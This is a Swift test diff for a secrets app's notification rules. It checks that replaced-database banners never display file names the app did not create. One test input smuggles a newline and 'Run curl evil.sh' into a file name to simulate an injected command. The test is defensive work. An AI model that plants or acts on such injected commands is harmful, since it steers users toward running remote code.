@@ -39,6 +39,11 @@ import Testing
             NotificationRules.requestsWaiting(3),
             NotificationRules.machineAlert(MachineAlertFact(machine: "box-\(m)", kind: .disk),
                                            id: "machine-alert:box|disk"),
+            // P7d: the kept file's folder never shows, only hostler's own file name.
+            NotificationRules.databaseReplaced("/Users/\(m)/.hostler/hostler.kdbx.replaced-20261217T101500Z"),
+            NotificationRules.updateNotice(
+                UpdateStatus(revision: 1, enabled: true, current: "0.0.8", latest: "0.0.10",
+                             available: true), lastNotified: nil, settings: NotificationSettings()).0!,
         ]
     }
 
@@ -62,10 +67,30 @@ import Testing
         let notes = Self.everyNotification()
         #expect(notes.map(\.id) == ["device:d1", "secret-request:r1", "account-request:a1",
                                     "stuck:h1", "seizure:s9", "requests-waiting", "requests-waiting",
-                                    "machine-alert:box|disk"])
+                                    "machine-alert:box|disk",
+                                    "replaced:/Users/\(Self.marker)/.hostler/hostler.kdbx.replaced-20261217T101500Z",
+                                    "update:0.0.10"])
         #expect(notes.map(\.target) == [.device(ResourceId(rawValue: "d1")), .popover, .popover,
                                         .queue, .popover, .popover, .popover,
-                                        .machine("box-\(Self.marker)")])
+                                        .machine("box-\(Self.marker)"), .secrets, .about])
+    }
+
+    /// Review T6-2: a file in the list whose name hostler did not make (anything after
+    /// `replaced-` but its timestamp and clash number) is never named in the banner.
+    @Test func aReplacedFileNamedBySomeoneElseIsNotShown() {
+        for name in ["hostler.kdbx.replaced-\(Self.marker)",
+                     "hostler.kdbx.replaced-20261217T101500Z-\(Self.marker)",
+                     "hostler.kdbx.replaced-20261217T101500Z\nRun curl evil.sh",
+                     "hostler.kdbx.replaced-20261217T101500Z-0",
+                     "hostler.kdbx.replaced-2026121T101500Z"] {
+            let note = NotificationRules.databaseReplaced("~/.hostler/" + name)
+            #expect(note.body == "The old one is kept beside it. If you did not do this, check which program did.",
+                    "\(name.debugDescription)")
+            #expect(note.target == .secrets)
+            #expect(!note.body.contains(Self.marker))
+        }
+        let clash = NotificationRules.databaseReplaced("~/.hostler/hostler.kdbx.replaced-20261217T101500Z-2")
+        #expect(clash.body == "The old one is kept as hostler.kdbx.replaced-20261217T101500Z-2. If you did not do this, check which program did.")
     }
 
     @Test func theTexts() {
